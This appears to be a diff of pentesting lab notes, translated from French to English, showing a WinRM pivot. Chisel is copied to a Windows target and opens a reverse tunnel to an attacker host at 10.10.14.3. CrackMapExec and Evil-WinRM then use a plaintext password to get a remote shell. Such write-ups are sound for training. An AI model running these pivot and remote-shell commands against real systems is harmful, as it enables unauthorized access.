@@ -1,15 +1,37 @@
 ---
+description: >-
+  Offensive security notes for Port Forwarding Pivot (5985 WinRM), with
+  practical commands, exploitation workflow, validation steps, and pentesting
+  context.
 icon: check-to-slot
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Pivotement Redirection de ports (5985 WinRM)
+# Port Forwarding Pivot (5985 WinRM)
 
 ## Chisel
 
 {% embed url="https://github.com/jpillora/chisel/releases" %}
 
-**Téléchargement et préparation des fichiers :**\
-Nous avons téléchargé les fichiers **Chisel** compressés, à savoir :
+**Downloading and preparing files:**\
+We downloaded the compressed **Chisel** files, namely:
 
 * `chisel-linux`
 * `chisel-windows.exe`
@@ -18,7 +40,7 @@ Nous avons téléchargé les fichiers **Chisel** compressés, à savoir :
 
 {% embed url="https://github.com/jpillora/chisel/releases/download/v1.10.1/chisel_1.10.1_windows_amd64.gz" %}
 
-Après les avoir extraits, nous avons transféré le fichier **Chisel** pour Windows vers la machine cible :
+After extracting the files, transfer the **Chisel** binary to the Windows target:
 
 ```bash
 copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
@@ -26,14 +48,14 @@ copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
 
 <figure><img src="../../.gitbook/assets/image (2493).png" alt=""><figcaption></figcaption></figure>
 
-**Mise en écoute sur la machine attaquante avec Chisel :**\
-Nous avons lancé **Chisel** en mode serveur sur la machine attaquante sur le port 8888 :
+**Listening on the attacking machine with Chisel:**\
+Launch **Chisel** in server mode on the attacking machine on port 8888:
 
 ```bash
 ./chisel-linux server -p 8888 -reverse
 ```
 
-Ensuite, sur la machine Windows cible, nous avons exécuté **Chisel** en mode client pour nous connecter à notre machine attaquante et rediriger le port 5985 vers notre machine :
+Then, on the Windows machine, execute **Chisel** in client mode and forward port 5985 back to the attacking machine:
 
 ```bash
 chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
@@ -41,24 +63,24 @@ chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
 
 <figure><img src="../../.gitbook/assets/{67FDA5FA-CB70-4448-A6D8-C4DFFDA14342}.png" alt=""><figcaption></figcaption></figure>
 
-**Vérification du port redirigé avec `lsof` :**\
-Nous avons vérifié que le port 5985 était bien en écoute après la redirection avec la commande :
+**Checking port forwarded with `lsof`:**\
+We have already verified that the port 5985 is well displayed after the redirection with the command:
 
 <figure><img src="../../.gitbook/assets/image (2494).png" alt=""><figcaption></figcaption></figure>
 
-**Connexion avec WinRM :**\
-Nous avons utilisé **CrackMapExec** pour tester la connexion via **WinRM** sur le port 5985 redirigé :
+**Connection with WinRM:**\
+We now used **CrackMapExec** to test the connection via **WinRM** on port 5985 redirected:
 
 ```bash
 crackmapexec winrm 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 ```
 
-* Nous avons obtenu le symbole **pwned**, confirmant que nous avions réussi à accéder à la machine via WinRM.
+* The **pwned** marker confirms that the credentials can access the machine through WinRM.
 
 <figure><img src="../../.gitbook/assets/{7D3C96BD-38E1-4A27-ABBD-256E01F7E278}.png" alt=""><figcaption></figcaption></figure>
 
-**Connexion finale avec Evil-WinRM :**\
-Enfin, nous avons utilisé **Evil-WinRM** pour obtenir un shell à distance en tant que **Chris** :
+**Final connection with Evil-WinRM:**\
+Finally, we used **Evil-WinRM** to get a remote shell as **Chris**:
 
 ```bash
 evil-winrm -i 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
